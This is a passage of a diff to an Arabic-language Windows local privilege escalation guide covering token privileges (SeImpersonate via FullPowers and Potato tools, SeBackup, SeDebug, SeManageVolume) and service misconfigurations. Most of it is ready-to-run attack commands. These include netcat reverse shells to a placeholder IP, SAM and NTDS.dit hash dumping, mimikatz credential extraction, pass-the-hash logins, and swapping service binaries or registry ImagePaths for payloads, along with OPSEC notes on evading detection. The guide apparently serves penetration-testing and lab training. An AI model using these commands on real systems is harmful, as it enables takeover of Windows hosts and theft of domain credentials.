+    F --&gt; N[Process جديد بالـ privileges الافتراضية&lt;br/&gt;ومعاها SeImpersonate]
+    N --&gt; P
+    P --&gt; S[NT AUTHORITY\SYSTEM]</pre></figure>
+<p class="k k-note"><strong>ليه الـ Task Scheduler بيرجّعها‏:‏</strong> أي حساب يقدر يعمل scheduled task لنفسه‏.‏ الـ process بتاع الـ task بيبدأ من خدمة Task Scheduler‏،‏ مش من الـ service المتفلترة‏،‏ فبياخد الـ privileges الافتراضية للحساب‏.‏ الاستثناء هو <strong>SeImpersonate</strong>‏:‏ مبترجعش غير لو الـ task طلبتها بالاسم في <code>RequiredPrivileges</code>‏.‏</p>
+<h5>1) اتأكد إن دي حالتك</h5>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>whoami                   <span class="c"> # <bdi dir="rtl">لازم local service أو network service</bdi></span>
+whoami /priv             <span class="c"> # <bdi dir="rtl">SeImpersonatePrivilege مش في القايمة خالص</bdi></span>
+
+<span class="c"># <bdi dir="rtl">هات اسم الـ service من الـ PID بتاع الـ process، وشوف الـ privileges المسموحة ليها</bdi></span>
+tasklist /svc /fi &quot;PID eq &lt;PID&gt;&quot;
+sc.exe qprivs &lt;SERVICE_NAME&gt;</code></pre></div>
+<p>مثال على token متفلتر‏:‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Privilege Name          Description              State
+======================= ======================== =======
+SeChangeNotifyPrivilege Bypass traverse checking Enabled
+SeCreateGlobalPrivilege Create global objects    Enabled</code></pre></div>
+<p class="k k-note"><strong>ملاحظة‏:‏</strong> فرّق بين <strong>Disabled</strong> و<strong>مش موجود</strong>‏.‏ لو SeImpersonate مكتوب قدامه <code>Disabled</code> يبقى هو معاك‏،‏ وشغّل الـ Potato على طول‏.‏ السيناريو ده للحالة اللي السطر نفسه مش ظاهر فيها‏.‏</p>
+<h5>2) رجّع الـ privileges بـ FullPowers</h5>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">shell تفاعلي في نفس الـ console</bdi></span>
+.\FullPowers.exe
+
+<span class="c"># <bdi dir="rtl">لو معاك reverse shell: افتح واحد جديد واخرج</bdi></span>
+.\FullPowers.exe -c &quot;C:\Users\Public\nc64.exe &lt;IP&gt; &lt;PORT&gt; -e cmd&quot; -z</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> <code>-c</code> الأمر اللي يشتغل بالـ token الجديد (الافتراضي <code>cmd.exe</code>)‏،‏ و<code>-z</code> يعمل الـ process ويخرج من غير تفاعل‏،‏ و<code>-x</code> يحاول ياخد مجموعة privileges أوسع (ممكن يفشل مع <code>NETWORK SERVICE</code>)‏،‏ و<code>-v</code> للـ debugging‏.‏ الـ privileges بترجع في <strong>الـ process الجديد بس</strong>‏،‏ والـ shell القديم بيفضل متفلتر‏،‏ فكمّل من الجديد‏.‏</p>
+<h5>3) نفس الفكرة يدوي من غير FullPowers</h5>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>$privs = &quot;SeAssignPrimaryTokenPrivilege&quot;,&quot;SeIncreaseQuotaPrivilege&quot;,&quot;SeImpersonatePrivilege&quot;,&quot;SeChangeNotifyPrivilege&quot;,&quot;SeCreateGlobalPrivilege&quot;
+<span class="c"># <bdi dir="rtl">لو إنت NETWORK SERVICE: خلي الـ UserId يبقى &quot;NT AUTHORITY\NETWORKSERVICE&quot;</bdi></span>
+$principal = New-ScheduledTaskPrincipal -UserId &quot;LOCALSERVICE&quot; -LogonType ServiceAccount -RequiredPrivilege $privs
+$action = New-ScheduledTaskAction -Execute &quot;C:\Users\Public\nc64.exe&quot; -Argument &quot;&lt;IP&gt; &lt;PORT&gt; -e cmd&quot;
+
+Register-ScheduledTask -TaskName &quot;&lt;TASK_NAME&gt;&quot; -Action $action -Principal $principal
+Start-ScheduledTask -TaskName &quot;&lt;TASK_NAME&gt;&quot;
+
+<span class="c"># <bdi dir="rtl">بعد ما الـ shell يوصل</bdi></span>
+Unregister-ScheduledTask -TaskName &quot;&lt;TASK_NAME&gt;&quot; -Confirm:$false</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> السطر المهم هو <code>-RequiredPrivilege</code>‏.‏ من غيره هترجع privileges زي SeAssignPrimaryToken‏،‏ بس من غير SeImpersonate‏.‏</p>
+<h5>4) اتأكد وكمّل لـ SYSTEM</h5>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">في الـ shell الجديد</bdi></span>
+whoami /priv             <span class="c"> # <bdi dir="rtl">دلوقتي SeImpersonatePrivilege ظاهر</bdi></span>
+.\GodPotato-NET4.exe -cmd &quot;cmd /c whoami&quot;
+.\GodPotato-NET4.exe -cmd &quot;C:\Users\Public\nc64.exe &lt;IP&gt; &lt;PORT2&gt; -e cmd&quot;</code></pre></div>
+<p>من هنا إنت في سيناريو SeImpersonate العادي‏:‏ اختار الـ Potato المناسب لإصدار الويندوز من الجدول اللي فوق‏.‏</p>
+<p class="k k-warn"><strong>حدود السيناريو‏:‏</strong> FullPowers معمول لـ <code>LOCAL SERVICE</code> و <code>NETWORK SERVICE</code> بس‏.‏ مش ليوزر عادي‏،‏ لأن الـ task بترجّع اللي الحساب أصلًا من حقه ومبتزودش عليه‏.‏ ولو الأداة فشلت‏،‏ شوف الأول الحساب يقدر يسجّل task ولا لأ‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> لو عملتها يدوي ومسحت الـ task‏،‏ و<span class="sig high" role="img" aria-label="صاخب"></span> لو نزّلت FullPowers و Potato على الـ disk لأنهم أدوات معروفة‏.‏ إنشاء الـ task بيتسجل كـ <strong>4698</strong> ومسحها <strong>4699</strong> (لو auditing الـ Other Object Access Events شغال)‏،‏ وكمان <strong>106</strong> و <strong>141</strong> في <code>Microsoft-Windows-TaskScheduler/Operational</code>‏.‏ وللـ blue team‏:‏ حساب service بيسجّل task لنفسه وبعدها يظهر process كـ SYSTEM حاجة تستاهل alert‏.‏</p>
+<blockquote>
+<p class="k k-lab"><strong>مثال تطبيقي‏:‏</strong> ثغرة في خدمة UPnP Device Host (<code>upnphost</code>) ادّتنا shell كـ <code>nt authority\local service</code> ‏←‏ <code>whoami /priv</code> فيه <code>SeChangeNotifyPrivilege</code> و <code>SeCreateGlobalPrivilege</code> بس ‏←‏ <code>FullPowers.exe -c &quot;C:\Users\Public\nc64.exe &lt;IP&gt; &lt;PORT&gt; -e cmd&quot; -z</code> ‏←‏ shell جديد فيه <code>SeImpersonatePrivilege  Enabled</code> ‏←‏ <code>GodPotato-NET4.exe -cmd &quot;cmd /c whoami&quot;</code> ‏←‏ <code>nt authority\system</code>‏.‏</p>
+</blockquote>
+<p class="k k-ref"><strong>المصادر‏:‏</strong> <a href="https://github.com/itm4n/FullPowers">FullPowers (itm4n)</a>‏،‏ <a href="https://itm4n.github.io/localservice-privileges/">Give Me Back My Privileges! Please? (itm4n)</a>‏،‏ <a href="https://hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/privilege-escalation-abusing-tokens.html">HackTricks – Abusing Tokens</a></p>
+<h3 id="Windows-Local-PrivEsc-s70">SeBackupPrivilege <a class="anchor" href="#Windows-Local-PrivEsc-s70" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>reg save hklm\sam C:\Users\Public\SAM.hive
 reg save hklm\system C:\Users\Public\SYSTEM.hive</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> الـ privilege ده بيخليك تقرا أي ملف (لأغراض الـ backup)‏.‏ <code>reg save</code> بيحفظ الـ SAM (فيه hashes اليوزرز المحليين) والـ SYSTEM (فيه الـ <strong>boot key</strong> اللي بيفك تشفير الـ SAM)‏.‏ انقلهم لجهازك وطلّع الـ hashes‏:‏</p>
@@ -786,7 +841,7 @@ reg save hklm\system C:\Users\Public\SYSTEM.hive</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> بيطلّع NTLM hashes كل اليوزرز المحليين‏.‏ بعدها <strong>Pass-the-Hash</strong> بـ hash الـ Administrator‏:‏</p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>impacket-psexec Administrator@&lt;IP&gt; -hashes :&lt;NTHASH&gt;
 evil-winrm -i &lt;IP&gt; -u Administrator -H &lt;NTHASH&gt;</code></pre></div>
-<h4 id="Windows-Local-PrivEsc-s70">على Domain Controller (NTDS.dit) <a class="anchor" href="#Windows-Local-PrivEsc-s70" aria-label="لينك القسم ده">#</a></h4>
+<h4 id="Windows-Local-PrivEsc-s71">على Domain Controller (NTDS.dit) <a class="anchor" href="#Windows-Local-PrivEsc-s71" aria-label="لينك القسم ده">#</a></h4>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/giuliano108/SeBackupPrivilege"><svg aria-hidden="true"><use href="#i-git"/></svg>giuliano108/SeBackupPrivilege</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">shadow copy لأن ntds.dit مقفول وهو شغال</bdi></span>
 <span class="c"># <bdi dir="rtl">ملف script.txt:</bdi></span>
@@ -799,7 +854,7 @@ robocopy /b z:\Windows\NTDS C:\Users\Public ntds.dit
 reg save hklm\system C:\Users\Public\SYSTEM.hive</code></pre></div>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>impacket-secretsdump -ntds ntds.dit -system SYSTEM.hive LOCAL</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> على الـ DC‏،‏ الـ hashes بتاعة <strong>كل يوزرز الدومين</strong> في <code>ntds.dit</code>‏.‏ الملف مقفول وقت التشغيل‏،‏ فبتعمل <strong>Shadow Copy</strong> بـ <code>diskshadow</code> وتنسخه بـ <code>robocopy /b</code> (الـ <code>/b</code> = backup mode بيستخدم SeBackupPrivilege ويتخطى الـ ACL)‏.‏ أداة <code>SeBackupPrivilege</code> بتوفر cmdlets بتعمل نفس الحاجة (<code>Copy-FileSeBackupPrivilege</code>)‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s71">SeRestorePrivilege / SeTakeOwnershipPrivilege <a class="anchor" href="#Windows-Local-PrivEsc-s71" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s72">SeRestorePrivilege / SeTakeOwnershipPrivilege <a class="anchor" href="#Windows-Local-PrivEsc-s72" aria-label="لينك القسم ده">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/xct/SeRestoreAbuse"><svg aria-hidden="true"><use href="#i-git"/></svg>xct/SeRestoreAbuse</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">SeTakeOwnership: خلي نفسك owner وادّي نفسك Full Control</bdi></span>
 takeown /f &quot;C:\Program Files\VulnApp\service.exe&quot;
@@ -812,11 +867,11 @@ icacls &quot;C:\Program Files\VulnApp\service.exe&quot; /grant &quot;%USERNAME%&
 <li><strong>SeTakeOwnership</strong>‏:‏ تقدر تاخد ملكية أي ملف‏،‏ والـ owner دايمًا يقدر يغيّر الـ ACL ‏←‏ تدّي نفسك Full Control وتستبدل binary بيشتغل كـ SYSTEM‏.‏</li>
 <li><strong>SeRestore</strong>‏:‏ تكتب على أي ملف أو registry key‏.‏ <code>SeRestoreAbuse</code> بيعدّل ImagePath بتاع خدمة (seclogon) في الـ registry ويشغّلها‏.‏</li>
 </ul>
-<h3 id="Windows-Local-PrivEsc-s72">SeDebugPrivilege <a class="anchor" href="#Windows-Local-PrivEsc-s72" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s73">SeDebugPrivilege <a class="anchor" href="#Windows-Local-PrivEsc-s73" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>mimikatz # privilege::debug
 mimikatz # sekurlsa::logonpasswords</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> بيخليك تفتح ذاكرة أي process حتى لو SYSTEM — يعني تقدر تقرا <strong>LSASS</strong> وتسحب الـ credentials‏،‏ أو تعمل inject في process شغال كـ SYSTEM (زي <code>winlogon.exe</code>) وتاخد الـ token بتاعه‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s73">SeManageVolumePrivilege <a class="anchor" href="#Windows-Local-PrivEsc-s73" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s74">SeManageVolumePrivilege <a class="anchor" href="#Windows-Local-PrivEsc-s74" aria-label="لينك القسم ده">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/CsEnox/SeManageVolumeExploit"><svg aria-hidden="true"><use href="#i-git"/></svg>CsEnox/SeManageVolumeExploit</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>.\SeManageVolumeExploit.exe         <span class="c"> # <bdi dir="rtl">بيدّي BUILTIN\Users صلاحية write على C:\</bdi></span>
 icacls C:\Windows\System32          <span class="c"> # <bdi dir="rtl">اتأكد</bdi></span></code></pre></div>
@@ -824,8 +879,8 @@ icacls C:\Windows\System32          <span class="c"> # <bdi dir="rtl">اتأكد
 <blockquote>
 <p class="k k-lab"><strong>مثال تطبيقي‏:‏</strong> RCE في web app على IIS ‏←‏ <code>whoami /priv</code> ‏←‏ <code>SeImpersonatePrivilege  Enabled</code> ‏←‏ <code>GodPotato.exe -cmd &quot;cmd /c whoami&quot;</code> ‏←‏ <code>nt authority\system</code>‏،‏ أو <code>PrintSpoofer64.exe -i -c cmd</code> لو الـ Spooler شغال‏.‏ وعلى MSSQL‏:‏ <code>xp_cmdshell &#39;whoami /priv&#39;</code> ‏←‏ نفس الحكاية مع حساب الخدمة‏.‏</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s74"><span class="num">7‏.‏</span> Services Exploitation <a class="anchor" href="#Windows-Local-PrivEsc-s74" aria-label="لينك القسم ده">#</a></h2>
-<h3 id="Windows-Local-PrivEsc-s75">Enumeration <a class="anchor" href="#Windows-Local-PrivEsc-s75" aria-label="لينك القسم ده">#</a></h3>
+<h2 id="Windows-Local-PrivEsc-s75"><span class="num">7‏.‏</span> Services Exploitation <a class="anchor" href="#Windows-Local-PrivEsc-s75" aria-label="لينك القسم ده">#</a></h2>
+<h3 id="Windows-Local-PrivEsc-s76">Enumeration <a class="anchor" href="#Windows-Local-PrivEsc-s76" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Get-Service
 Get-Service | Select-Object DisplayName,Status,ServiceName,Can*
 Get-CimInstance -ClassName win32_service | Select Name,State,StartMode,StartName,PathName | Where-Object {$_.State -like 'Running'}
@@ -839,7 +894,7 @@ ConvertFrom-SddlString -Sddl &quot;&lt;SDDL&gt;&quot; -Type ServiceRights  <span
 <li><strong><code>PathName</code></strong> — مسار الـ binary (فيه مسافات من غير quotes؟ الملف نفسه قابل للكتابة؟)‏.‏</li>
 <li><strong>الصلاحيات (SDDL)</strong> — تقدر تغيّر إعداداتها؟ تقدر تعمل لها start / stop؟</li>
 </ol>
-<h3 id="Windows-Local-PrivEsc-s76">فهم الـ SDDL بتاع الـ Services <a class="anchor" href="#Windows-Local-PrivEsc-s76" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s77">فهم الـ SDDL بتاع الـ Services <a class="anchor" href="#Windows-Local-PrivEsc-s77" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>D:(A;;CCLCSWRPWPDTLOCRRC;;;SY)(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;BA)(A;;CCLCSWLOCRRC;;;IU)(A;;RPWPDC;;;AU)</code></pre></div>
 <div class="table" tabindex="0"><table><thead><tr>
 <th>الجزء</th>
@@ -875,7 +930,7 @@ ConvertFrom-SddlString -Sddl &quot;&lt;SDDL&gt;&quot; -Type ServiceRights  <span
 </tr>
 </tbody></table></div>
 <p class="k k-target">في المثال ده آخر ACE‏:‏ <code>(A;;RPWPDC;;;AU)</code> ‏←‏ <strong>أي يوزر عامل login</strong> يقدر يعمل start و stop و <strong>يغيّر الإعدادات</strong> = SYSTEM‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s77">7.1 Weak Service Permissions (تعديل الـ binPath) <a class="anchor" href="#Windows-Local-PrivEsc-s77" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s78">7.1 Weak Service Permissions (تعديل الـ binPath) <a class="anchor" href="#Windows-Local-PrivEsc-s78" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>sc.exe config &lt;SERVICE&gt; binPath= &quot;C:\Users\Public\nc64.exe &lt;IP&gt; &lt;PORT&gt; -e cmd.exe&quot;
 sc.exe config &lt;SERVICE&gt; obj= LocalSystem         <span class="c"> # <bdi dir="rtl">لو مش شغالة كـ SYSTEM</bdi></span>
 sc.exe stop &lt;SERVICE&gt;
@@ -883,14 +938,14 @@ sc.exe start &lt;SERVICE&gt;</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> لو معاك <code>SERVICE_CHANGE_CONFIG</code> (DC)‏،‏ بتغيّر مسار الـ binary لأي أمر إنت عايزه‏،‏ وأول ما الخدمة تبدأ بيتنفذ كـ SYSTEM‏.‏ ⚠️ لازم مسافة بعد <code>binPath=</code>‏.‏ الخدمة هتفشل تبدأ (لأن nc مش service حقيقي) بس الأمر بيكون اتنفذ — للـ shell الثابت استخدم payload بيعمل process جديد أو <code>cmd /c net localgroup administrators &lt;user&gt; /add</code>‏.‏</p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>sc.exe sdset &lt;SERVICE&gt; &quot;&lt;NEW_SDDL&gt;&quot;</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> لو معاك <code>WD</code> (WRITE_DAC) على الخدمة‏،‏ تقدر تكتب SDDL جديد يدّيك كل الصلاحيات‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s78">7.2 Weak Service Binary Permissions <a class="anchor" href="#Windows-Local-PrivEsc-s78" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s79">7.2 Weak Service Binary Permissions <a class="anchor" href="#Windows-Local-PrivEsc-s79" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>icacls &quot;C:\Program Files\VulnApp\service.exe&quot;
 <span class="c"># <bdi dir="rtl">لو BUILTIN\Users:(F) أو (M):</bdi></span>
 move &quot;C:\Program Files\VulnApp\service.exe&quot; &quot;C:\Program Files\VulnApp\service.exe.bak&quot;
 copy C:\Users\Public\evil.exe &quot;C:\Program Files\VulnApp\service.exe&quot;
 sc.exe stop VulnSvc; sc.exe start VulnSvc        <span class="c"> # <bdi dir="rtl">أو استنى restart</bdi></span></code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> لو تقدر تكتب على الـ exe نفسه‏،‏ استبدله بـ payload‏.‏ لو مش قادر تعمل restart للخدمة وهي <code>AUTO_START</code>‏،‏ ممكن تعمل restart للجهاز (<code>shutdown /r /t 0</code>) لو معاك <code>SeShutdownPrivilege</code>‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s79">7.3 Unquoted Service Path <a class="anchor" href="#Windows-Local-PrivEsc-s79" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s80">7.3 Unquoted Service Path <a class="anchor" href="#Windows-Local-PrivEsc-s80" aria-label="لينك القسم ده">#</a></h3>
 <figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart LR
     P[&quot;C:\Program Files\My App\Service Folder\svc.exe&lt;br/&gt;(من غير quotes)&quot;] --&gt; T1[&quot;1. C:\Program.exe&quot;]
     T1 --&gt; T2[&quot;2. C:\Program Files\My.exe&quot;]
@@ -905,31 +960,31 @@ wmic service get name,pathname,startmode | findstr /i /v &quot;C:\Windows\\&quot
 icacls &quot;C:\Program Files\My App&quot;</code></pre></div>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>copy C:\Users\Public\evil.exe &quot;C:\Program Files\My App\Service.exe&quot;
 sc.exe stop &lt;SERVICE&gt;; sc.exe start &lt;SERVICE&gt;</code></pre></div>
-<h3 id="Windows-Local-PrivEsc-s80">7.4 Weak Service Registry Permissions <a class="anchor" href="#Windows-Local-PrivEsc-s80" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s81">7.4 Weak Service Registry Permissions <a class="anchor" href="#Windows-Local-PrivEsc-s81" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Get-Acl HKLM:\SYSTEM\CurrentControlSet\Services\&lt;SERVICE&gt; | Format-List
 Set-ItemProperty -Path &quot;HKLM:\SYSTEM\CurrentControlSet\Services\&lt;SERVICE&gt;&quot; -Name ImagePath -Value &quot;C:\Users\Public\evil.exe&quot;
 Get-ItemProperty -Path &quot;HKLM:\SYSTEM\CurrentControlSet\Services\&lt;SERVICE&gt;&quot;</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> إعدادات كل service متخزنة في <code>HKLM\SYSTEM\CurrentControlSet\Services\&lt;name&gt;</code>‏.‏ لو مش قادر تعدّل الخدمة بـ <code>sc</code> بس الـ registry key بتاعها قابل للكتابة (<code>FullControl</code> أو <code>SetValue</code> لـ Users)‏،‏ عدّل <code>ImagePath</code> مباشرةً — نفس نتيجة <code>sc config binPath</code>‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s81">7.5 Registry AppendData / CreateSubKey (Perfusion) <a class="anchor" href="#Windows-Local-PrivEsc-s81" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s82">7.5 Registry AppendData / CreateSubKey (Perfusion) <a class="anchor" href="#Windows-Local-PrivEsc-s82" aria-label="لينك القسم ده">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/itm4n/Perfusion"><svg aria-hidden="true"><use href="#i-git"/></svg>itm4n/Perfusion</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>.\Perfusion.exe -c cmd -i</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> حتى لو مش قادر تعدّل قيم الـ service key‏،‏ لو تقدر <strong>تعمل subkey جديد</strong> جواه (CreateSubKey / AppendData) — زي خدمتي <code>RpcEptMapper</code> و <code>Dnscache</code> على <strong>Windows 7 / Server 2008 R2</strong> — تقدر تعمل key اسمه <code>Performance</code> وتحدد فيه DLL‏.‏ لما أي حد يطلب performance counters (WMI) بيتحمّل الـ DLL بتاعتك جوه process بيشتغل كـ SYSTEM‏.‏ Perfusion بيعمل ده أوتوماتيك‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s82">7.6 Recovery Actions <a class="anchor" href="#Windows-Local-PrivEsc-s82" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s83">7.6 Recovery Actions <a class="anchor" href="#Windows-Local-PrivEsc-s83" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>sc.exe qfailure &lt;SERVICE&gt;</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> الـ services ممكن يتحدد لها أمر يتنفذ <strong>لما تقع</strong> (Run a program)‏.‏ لو البرنامج المحدد قابل للكتابة‏،‏ أو تقدر تغيّر الـ recovery action‏،‏ وتقدر توقّع الخدمة ‏←‏ كودك يتنفذ بصلاحياتها‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s83">7.7 Service مقفولة (Disabled) <a class="anchor" href="#Windows-Local-PrivEsc-s83" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s84">7.7 Service مقفولة (Disabled) <a class="anchor" href="#Windows-Local-PrivEsc-s84" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>sc.exe config &lt;SERVICE&gt; start= demand     <span class="c"> # <bdi dir="rtl">لو معاك صلاحية تغيير الإعدادات</bdi></span>
 sc.exe config &lt;SERVICE&gt; depend= &quot;&quot;        <span class="c"> # <bdi dir="rtl">لو معتمدة على service مقفولة</bdi></span></code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> ساعات تلاقي service ضعيفة بس <code>START_TYPE = DISABLED</code>‏.‏ لو معاك <code>DC</code> (change config) تقدر تخليها <code>demand</code> (manual) وتشغّلها‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s84">إدارة الـ Services <a class="anchor" href="#Windows-Local-PrivEsc-s84" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s85">إدارة الـ Services <a class="anchor" href="#Windows-Local-PrivEsc-s85" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>sc.exe create SimpleService binPath= &quot;C:\Users\Public\simpleService.exe&quot;  <span class="c"> # <bdi dir="rtl">إنشاء (محتاج admin)</bdi></span>
 sc.exe delete SimpleService                                               <span class="c"> # <bdi dir="rtl">حذف</bdi></span>
 Restart-Service -Name SimpleService</code></pre></div>
-<h3 id="Windows-Local-PrivEsc-s85">الـ DLLs اللي بتحمّلها service <a class="anchor" href="#Windows-Local-PrivEsc-s85" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s86">الـ DLLs اللي بتحمّلها service <a class="anchor" href="#Windows-Local-PrivEsc-s86" aria-label="لينك القسم ده">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://learn.microsoft.com/en-us/sysinternals/downloads/listdlls">Microsoft Sysinternals ListDLLs</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>.\Listdlls64.exe /accepteula simpleService</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> بيعرض الـ DLLs اللي الـ process محمّلها — مفيد عشان تلاقي DLL من فولدر إنت تقدر تكتب فيه (القسم 9)‏.‏</p>
-<h2 id="Windows-Local-PrivEsc-s86"><span class="num">8‏.‏</span> Programs &amp; Processes <a class="anchor" href="#Windows-Local-PrivEsc-s86" aria-label="لينك القسم ده">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s87"><span class="num">8‏.‏</span> Programs &amp; Processes <a class="anchor" href="#Windows-Local-PrivEsc-s87" aria-label="لينك القسم ده">#</a></h2>
 <figure><img src="images/diag-lpe-programs.png" alt="البرامج والـ processes" width="1500" height="297" loading="lazy" decoding="async"><figcaption>دوّر على‏:‏ <strong>برامج متسطبة</strong> بنسخ فيها CVE أو فولدرات writable ‏←‏ <strong>processes كـ SYSTEM</strong> ملفاتها writable ‏←‏ <strong>بورتات على 127.0.0.1</strong> (لوحات إدارة داخلية) ‏←‏ <strong>command lines</strong> فيها باسوردات‏.‏</figcaption></figure>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Get-Process
 Get-CimInstance win32_process | select ProcessId,Name,ExecutablePath,CommandLine
@@ -947,19 +1002,19 @@ Get-ChildItem &quot;C:\Program Files&quot;, &quot;C:\Program Files (x86)&quot;</
 <li><strong>نسخ قديمة</strong> من برامج ليها CVE معروف (دوّر بالـ DisplayVersion)‏.‏</li>
 <li><code>CommandLine</code> ساعات فيه باسوردات متمررة كـ arguments‏.‏</li>
 </ul>
-<h3 id="Windows-Local-PrivEsc-s87">فولدرات البرامج القابلة للكتابة <a class="anchor" href="#Windows-Local-PrivEsc-s87" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s88">فولدرات البرامج القابلة للكتابة <a class="anchor" href="#Windows-Local-PrivEsc-s88" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>.\accesschk.exe /accepteula -uwdqs Users &quot;C:\Program Files&quot;
 .\accesschk.exe /accepteula -uwdqs &quot;Authenticated Users&quot; &quot;C:\Program Files (x86)&quot;
 Get-ChildItem &quot;C:\Program Files&quot;,&quot;C:\Program Files (x86)&quot; -Directory | %{ $a = icacls $_.FullName; if ($a -match &quot;(Everyone|Users|Authenticated Users):\(.*(F|M|W)&quot;) { $_.FullName } }</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> لو فولدر برنامج بيشتغل كـ SYSTEM (service) أو بيشغّله أدمن قابل للكتابة‏،‏ تقدر تستبدل الـ exe أو تحط DLL جنبه (DLL Hijacking – القسم 9)‏.‏</p>
